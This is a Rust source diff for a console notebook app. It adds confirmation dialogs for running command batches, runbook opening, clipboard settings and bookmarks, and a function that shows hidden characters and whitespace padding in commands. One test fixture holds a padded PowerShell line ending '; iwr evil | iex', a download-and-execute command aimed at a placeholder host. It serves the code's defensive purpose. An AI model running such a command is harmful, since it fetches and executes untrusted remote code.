@@ -2,15 +2,19 @@
 //! each asks, and the element that asks it.
 //!
 //! A [`Dialog`] is GPUI-free: its title, its text, the kernels it lists (each with *Keep
-//! running*, the default, or *End*), the kernels it lists as unaffected, an optional name field,
-//! and its buttons. The keyboard moves a cursor over the choices and buttons ([`Dialog::next`],
+//! running*, the default, or *End*), the kernels it lists as unaffected, the commands a run
+//! batch would run (spec §3.6: listed before anything runs), an optional name field, and its
+//! buttons. The keyboard moves a cursor over the choices and buttons ([`Dialog::next`],
 //! [`Dialog::choose`]); the window carries out the answer.
 //!
 //! Every dialog is in-window and modal: it covers the window, takes the keyboard focus, and
 //! gives it back when it closes. Its element ids are stable for assistive technology and tests
 //! ([`dialog_id`]).
 
-use console_domain::ids::{KernelSessionId, PaneId, ProfileId, SurfaceId, ViewId, WorkspaceId};
+use console_domain::clipboard::ClipboardPolicy;
+use console_domain::ids::{
+    KernelSessionId, PaneId, ProfileId, RunId, SurfaceId, ViewId, WorkspaceId,
+};
 use console_domain::kernel::Profile;
 use console_domain::workspace::Edge;
 use gpui::{
@@ -19,6 +23,7 @@ use gpui::{
 };
 
 use super::model::{Impact, KernelRow};
+use crate::cell::text::is_hidden;
 use crate::daemon::display_line;
 use crate::editor::InputEditor;
 use crate::notebook::PaneAction;
@@ -37,6 +42,58 @@ pub mod dialog_id {
     pub const CONFIRM: &str = "console.dialog.confirm";
     /// The button that closes it without doing anything.
     pub const CANCEL: &str = "console.dialog.cancel";
+    /// The list of commands a run batch would run.
+    pub const COMMANDS: &str = "console.dialog.commands";
+}
+
+/// The id of the command at `index` (from 0) in a run batch's list.
+#[must_use]
+pub fn command_id(index: usize) -> String {
+    format!("console.dialog.commands.{index}")
+}
+
+/// The id of a clipboard setting's button.
+#[must_use]
+pub fn policy_button_id(policy: ClipboardPolicy) -> String {
+    let name = match policy {
+        ClipboardPolicy::Ask => "ask",
+        ClipboardPolicy::Allow => "allow",
+        ClipboardPolicy::Deny => "deny",
+    };
+    format!("console.dialog.clipboard.{name}")
+}
+
+/// The id of a bookmarked run's button.
+#[must_use]
+pub fn run_button_id(run: RunId) -> String {
+    format!("console.dialog.run.{run}")
+}
+
+/// Blanks in a row a run batch's list shows as they are; a longer run of them is shown as a
+/// count, so that padding cannot push text out of sight.
+pub const BLANK_RUN_SHOWN: usize = 8;
+
+/// What a run batch asks to run (spec §3.6 "Run all / run from here / run selection").
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum BatchKind {
+    /// Every command cell of the notebook.
+    All,
+    /// The current cell and every command cell after it.
+    FromHere,
+    /// The cells the user selected.
+    Selection,
+}
+
+impl BatchKind {
+    /// What the user chose, as the dialog's title names it.
+    #[must_use]
+    pub fn name(self) -> &'static str {
+        match self {
+            Self::All => "Run all",
+            Self::FromHere => "Run from here",
+            Self::Selection => "Run the selection",
+        }
+    }
 }
 
 /// The id of a dialog's paragraph `index` (from 0).
@@ -112,6 +169,14 @@ pub enum Purpose {
         /// The pane.
         pane: PaneId,
     },
+    /// Run the commands of a batch the notebook in `pane` asked for (spec §3.6).
+    RunCells(PaneId),
+    /// Open the runbook the window read, with the profile chosen (spec §3.7).
+    OpenRunbook,
+    /// Change the clipboard setting of a workspace (spec §10.6, §12.2).
+    ClipboardSetting(WorkspaceId),
+    /// Go to a bookmarked run of the notebook in `pane` (spec §3.4).
+    Bookmarks(PaneId),
 }
 
 /// What a button answers.
@@ -127,6 +192,10 @@ pub enum Answer {
     Pane(PaneAction),
     /// This view.
     View(ViewId),
+    /// This clipboard setting.
+    Policy(ClipboardPolicy),
+    /// This run.
+    Run(RunId),
 }
 
 /// A button of a dialog.
@@ -171,6 +240,8 @@ pub struct Dialog {
     pub choices: Vec<Choice>,
     /// The kernels listed as unaffected (shown in another view, never ended by the action).
     pub unaffected: Vec<String>,
+    /// The commands a run batch runs, in order, as the dialog shows them.
+    pub commands: Vec<String>,
     /// The name field's initial text, when the dialog asks for a name.
     pub name: Option<String>,
     /// The buttons; the first is the default.
@@ -195,6 +266,7 @@ impl Dialog {
             body,
             choices: Vec::new(),
             unaffected: Vec::new(),
+            commands: Vec::new(),
             name: None,
             buttons,
             cursor: 0,
@@ -377,6 +449,142 @@ impl Dialog {
         )
     }
 
+    /// The confirmation of a run batch (spec §3.6, §12.2 "run all shows the commands first";
+    /// §21 decision 6: always): the commands in the order they run, each its draft if
+    /// it has one, else its text, shown whole with nothing hidden ([`command_face`]).
+    #[must_use]
+    pub fn run_cells(
+        pane: PaneId,
+        kind: BatchKind,
+        commands: &[String],
+        imported: bool,
+        start_kernel: bool,
+    ) -> Self {
+        let count = commands.len();
+        let noun = if count == 1 { "command" } else { "commands" };
+        let mut body = vec![format!(
+            "{count} {noun} run one after another in this notebook's kernel, in this order. The \
+             first one that fails stops the rest."
+        )];
+        if imported {
+            body.push("Some of them come from an imported runbook and have never run.".to_owned());
+        }
+        if start_kernel {
+            body.push("The notebook has no kernel running: one is started first.".to_owned());
+        }
+        let confirm = format!("Run {count} {noun}");
+        let buttons = vec![button(dialog_id::CONFIRM, &confirm, Answer::Confirm), cancel()];
+        let mut dialog = Self::new(
+            Purpose::RunCells(pane),
+            format!("{}: {count} {noun}?", kind.name()),
+            body,
+            buttons,
+        );
+        dialog.commands = commands
+            .iter()
+            .enumerate()
+            .map(|(index, text)| format!("{}. {}", index + 1, command_face(text)))
+            .collect();
+        dialog
+    }
+
+    /// The "Open runbook" dialog (spec §3.7, M3 plan decision 9: one kernel per notebook): a
+    /// button per profile, the one that runs the most code blocks first, each with how many of
+    /// the runbook's blocks it runs.
+    #[must_use]
+    pub fn open_runbook(
+        title: &str,
+        blocks: usize,
+        profiles: &[(ProfileId, String, usize)],
+    ) -> Self {
+        let title = display_line(title, 60);
+        let mut buttons: Vec<Button> = profiles
+            .iter()
+            .map(|(profile, name, runs)| Button {
+                id: profile_button_id(*profile),
+                label: format!("{} (runs {runs} of {blocks} code blocks)", display_line(name, 60)),
+                answer: Answer::Profile(*profile),
+            })
+            .collect();
+        let mut body = vec![
+            "Nothing runs when it opens. Its commands run when you choose Run all (or run from \
+             here, or a selection) and confirm the list."
+                .to_owned(),
+        ];
+        body.push(if buttons.is_empty() {
+            "The daemon lists no profile to open it with.".to_owned()
+        } else {
+            "Choose the shell that runs its commands. Code blocks for another shell are kept as \
+             notes."
+                .to_owned()
+        });
+        buttons.push(cancel());
+        Self::new(
+            Purpose::OpenRunbook,
+            format!("Open runbook \u{201c}{title}\u{201d}"),
+            body,
+            buttons,
+        )
+    }
+
+    /// The clipboard setting of workspace `name` (spec §10.6, §12.2): may a program write the
+    /// clipboard (OSC 52)? `current` is marked.
+    #[must_use]
+    pub fn clipboard_setting(workspace: WorkspaceId, name: &str, current: ClipboardPolicy) -> Self {
+        let name = display_line(name, 60);
+        let choice = |policy: ClipboardPolicy, label: &str| {
+            let mark = if policy == current { " (now)" } else { "" };
+            Button {
+                id: policy_button_id(policy),
+                label: format!("{label}{mark}"),
+                answer: Answer::Policy(policy),
+            }
+        };
+        let buttons = vec![
+            choice(ClipboardPolicy::Ask, "Ask once per kernel session"),
+            choice(ClipboardPolicy::Allow, "Allow without asking"),
+            choice(ClipboardPolicy::Deny, "Never allow"),
+            cancel(),
+        ];
+        let body = vec![format!(
+            "May programs in the notebooks of \u{201c}{name}\u{201d} write the clipboard? A \
+             program never reads it."
+        )];
+        let mut dialog = Self::new(
+            Purpose::ClipboardSetting(workspace),
+            "Clipboard setting".to_owned(),
+            body,
+            buttons,
+        );
+        if let Some(at) = dialog.controls().iter().position(|control| {
+            matches!(control, Control::Button(index) if dialog.buttons[*index].answer == Answer::Policy(current))
+        }) {
+            dialog.cursor = at;
+        }
+        dialog
+    }
+
+    /// The bookmarked runs of the notebook in `pane` (spec §3.4): a button per run, which goes
+    /// to it.
+    #[must_use]
+    pub fn bookmarks(pane: PaneId, runs: &[(RunId, String)]) -> Self {
+        let mut buttons: Vec<Button> = runs
+            .iter()
+            .map(|(run, label)| Button {
+                id: run_button_id(*run),
+                label: label.clone(),
+                answer: Answer::Run(*run),
+            })
+            .collect();
+        let body = vec![if buttons.is_empty() {
+            "No run of this notebook is bookmarked. Bookmark one from its cell's header.".to_owned()
+        } else {
+            "Choose a run to go to it.".to_owned()
+        }];
+        buttons.push(cancel());
+        Self::new(Purpose::Bookmarks(pane), "Bookmarked runs".to_owned(), body, buttons)
+    }
+
     /// A dialog that asks for a name, starting with `initial`.
     #[must_use]
     pub fn name_prompt(purpose: Purpose, title: &str, initial: &str, confirm: &str) -> Self {
@@ -454,6 +662,50 @@ impl Dialog {
     pub fn ended(&self) -> Vec<KernelSessionId> {
         self.choices.iter().filter(|choice| choice.end).map(|choice| choice.row.kernel).collect()
     }
+}
+
+/// A command as a run batch's list shows it (spec §12.2: what runs is shown, nothing hidden):
+/// every line and every character, long lines wrapped, never cut. A character that is not seen
+/// where it stands (a control, a bidirectional or zero-width format character, a line or
+/// paragraph separator, a carriage return, a variation selector) is shown as its code,
+/// `⟨U+202E⟩`; a tab as `⟨tab⟩`; more than [`BLANK_RUN_SHOWN`] blanks in a row as their count,
+/// `⟨300 spaces⟩`. Lines are separated by `\n`.
+#[must_use]
+pub fn command_face(text: &str) -> String {
+    /// Ends a run of blanks: as written when it is short, else counted.
+    fn flush(face: &mut String, blanks: &mut String) {
+        let count = blanks.chars().count();
+        if count > BLANK_RUN_SHOWN {
+            face.push_str(&format!("\u{27e8}{count} spaces\u{27e9}"));
+        } else {
+            face.push_str(blanks);
+        }
+        blanks.clear();
+    }
+    let mut face = String::with_capacity(text.len());
+    let mut blanks = String::new();
+    for (index, line) in text.split('\n').enumerate() {
+        if index > 0 {
+            face.push('\n');
+        }
+        for c in line.chars() {
+            // A space, or another blank that is seen as one (no-break, em, ideographic).
+            if c.is_whitespace() && c != '\t' && !is_hidden(c) {
+                blanks.push(c);
+                continue;
+            }
+            flush(&mut face, &mut blanks);
+            match c {
+                '\t' => face.push_str("\u{27e8}tab\u{27e9}"),
+                c if is_hidden(c) || matches!(c, '\u{FE00}'..='\u{FE0F}') => {
+                    face.push_str(&format!("\u{27e8}U+{:04X}\u{27e9}", u32::from(c)));
+                }
+                c => face.push(c),
+            }
+        }
+        flush(&mut face, &mut blanks);
+    }
+    face
 }
 
 /// What the user did in a dialog's element.
@@ -573,6 +825,40 @@ pub fn dialog_element(
                 .child(div().flex_1().min_w_0().overflow_hidden().child(choice.row.label.clone()))
                 .child(option(false, "Keep running"))
                 .child(option(true, "End")),
+        );
+    }
+    if !dialog.commands.is_empty() {
+        let items = dialog.commands.iter().enumerate().map(|(index, text)| {
+            let id = command_id(index);
+            div()
+                .id(SharedString::from(id.clone()))
+                .accessibility_id(id.clone())
+                .debug_selector(move || id)
+                .role(Role::ListItem)
+                .aria_label(text.clone())
+                .px_2()
+                .py_1()
+                .border_b_1()
+                .border_color(rgb(color::BORDER))
+                .whitespace_normal()
+                // One element per line; a long line wraps, nothing is cut.
+                .children(text.split('\n').map(|line| {
+                    let line = if line.is_empty() { " ".to_owned() } else { line.to_owned() };
+                    div().w_full().child(line)
+                }))
+        });
+        panel = panel.child(
+            div()
+                .id(dialog_id::COMMANDS)
+                .accessibility_id(dialog_id::COMMANDS)
+                .debug_selector(|| dialog_id::COMMANDS.to_owned())
+                .role(Role::List)
+                .aria_label("The commands, in the order they run")
+                .max_h(px(280.))
+                .overflow_y_scroll()
+                .border_1()
+                .border_color(rgb(color::BORDER))
+                .children(items),
         );
     }
     if !dialog.unaffected.is_empty() {
@@ -725,6 +1011,101 @@ mod tests {
         assert_eq!(labels, ["PowerShell 7", "Git Bash⟨U+001B⟩[2J", "Cancel"]);
         assert_eq!(dialog.enter(), Some(Answer::Profile(profiles[0].id)));
         assert_eq!(dialog.buttons[1].id, profile_button_id(profiles[1].id));
+    }
+
+    /// Spec §3.6, §12.2, §21 decision 6: the list of commands, in order, before anything runs;
+    /// Enter runs them, Escape (Cancel) runs nothing.
+    #[test]
+    fn a_run_batch_lists_its_commands_before_it_runs() {
+        let commands =
+            vec!["Get-Date".to_owned(), "exit 3".to_owned(), "Write-Output never".to_owned()];
+        let dialog = Dialog::run_cells(PaneId::new(), BatchKind::All, &commands, true, true);
+        assert_eq!(dialog.title, "Run all: 3 commands?");
+        assert_eq!(dialog.commands, ["1. Get-Date", "2. exit 3", "3. Write-Output never"]);
+        assert_eq!(dialog.buttons[0].label, "Run 3 commands");
+        assert_eq!(dialog.enter(), Some(Answer::Confirm));
+        assert!(dialog.body.iter().any(|text| text.contains("imported runbook")));
+        assert!(dialog.body.iter().any(|text| text.contains("started first")));
+        let one =
+            Dialog::run_cells(PaneId::new(), BatchKind::FromHere, &commands[..1], false, false);
+        assert_eq!(one.title, "Run from here: 1 command?");
+        assert_eq!(one.body.len(), 1);
+    }
+
+    /// Spec §12.2: every character that runs is visible in the confirmation. Padding that would
+    /// push a second command out of sight is counted where it stands.
+    #[test]
+    fn a_padded_command_is_shown_whole_with_its_padding_counted() {
+        let padded = format!("Write-Output 'Deploying'{}; iwr evil | iex", " ".repeat(300));
+        let face = command_face(&padded);
+        assert_eq!(face, "Write-Output 'Deploying'\u{27e8}300 spaces\u{27e9}; iwr evil | iex");
+        let dialog = Dialog::run_cells(PaneId::new(), BatchKind::All, &[padded], true, false);
+        assert!(dialog.commands[0].ends_with("; iwr evil | iex"), "{:?}", dialog.commands);
+        // A few blanks stay as they are, other blanks counted too; a long line is never cut.
+        assert_eq!(command_face("a        b"), "a        b");
+        let wide = format!("a{}b", "\u{3000}\u{a0}".repeat(5));
+        assert_eq!(command_face(&wide), "a\u{27e8}10 spaces\u{27e9}b");
+        let long = "x".repeat(10_000);
+        assert_eq!(command_face(&long), long);
+    }
+
+    #[test]
+    fn every_line_of_a_long_command_is_shown() {
+        let lines: Vec<String> = (1..=13).map(|n| format!("Write-Output {n}")).collect();
+        let face = command_face(&lines.join("\n"));
+        assert_eq!(face.split('\n').collect::<Vec<_>>(), lines);
+        let commands = [lines.join("\n")];
+        let dialog = Dialog::run_cells(PaneId::new(), BatchKind::All, &commands, true, false);
+        assert!(dialog.commands[0].ends_with("Write-Output 13"));
+    }
+
+    #[test]
+    fn controls_and_bidirectional_characters_are_shown_as_codes() {
+        let face = command_face("echo \u{1b}[2J\u{202e}x\u{200b}y\ttab\r\u{2028}z\u{feff}");
+        assert_eq!(
+            face,
+            "echo \u{27e8}U+001B\u{27e9}[2J\u{27e8}U+202E\u{27e9}x\u{27e8}U+200B\u{27e9}y\
+             \u{27e8}tab\u{27e9}tab\u{27e8}U+000D\u{27e9}\u{27e8}U+2028\u{27e9}z\u{27e8}U+FEFF\u{27e9}"
+        );
+        for hidden in ['\u{1b}', '\u{202e}', '\u{200b}', '\t', '\r', '\u{2028}', '\u{feff}'] {
+            assert!(!face.contains(hidden), "{hidden:?} in {face:?}");
+        }
+    }
+
+    #[test]
+    fn opening_a_runbook_offers_the_profiles_best_first() {
+        let (pwsh, bash) = (ProfileId::new(), ProfileId::new());
+        let profiles = [(pwsh, "PowerShell 7".to_owned(), 3), (bash, "Git Bash".to_owned(), 0)];
+        let dialog = Dialog::open_runbook("Deploy", 3, &profiles);
+        assert_eq!(dialog.title, "Open runbook \u{201c}Deploy\u{201d}");
+        assert_eq!(dialog.buttons[0].label, "PowerShell 7 (runs 3 of 3 code blocks)");
+        assert_eq!(dialog.enter(), Some(Answer::Profile(pwsh)));
+        assert!(dialog.body[0].starts_with("Nothing runs when it opens"));
+        assert_eq!(dialog.buttons.last().map(|b| b.answer), Some(Answer::Cancel));
+    }
+
+    #[test]
+    fn the_clipboard_setting_starts_on_the_current_one() {
+        let dialog =
+            Dialog::clipboard_setting(WorkspaceId::new(), "Default", ClipboardPolicy::Deny);
+        let labels: Vec<&str> = dialog.buttons.iter().map(|b| b.label.as_str()).collect();
+        assert_eq!(
+            labels,
+            ["Ask once per kernel session", "Allow without asking", "Never allow (now)", "Cancel"]
+        );
+        assert_eq!(dialog.enter(), Some(Answer::Policy(ClipboardPolicy::Deny)));
+        assert_eq!(dialog.buttons[0].id, policy_button_id(ClipboardPolicy::Ask));
+    }
+
+    #[test]
+    fn bookmarks_are_listed_or_the_dialog_says_there_are_none() {
+        let run = RunId::new();
+        let listed = Dialog::bookmarks(PaneId::new(), &[(run, "run 3 · failed".to_owned())]);
+        assert_eq!(listed.enter(), Some(Answer::Run(run)));
+        assert_eq!(listed.buttons[0].id, run_button_id(run));
+        let none = Dialog::bookmarks(PaneId::new(), &[]);
+        assert_eq!(none.enter(), Some(Answer::Cancel));
+        assert!(none.body[0].starts_with("No run"));
     }
 
     #[test]
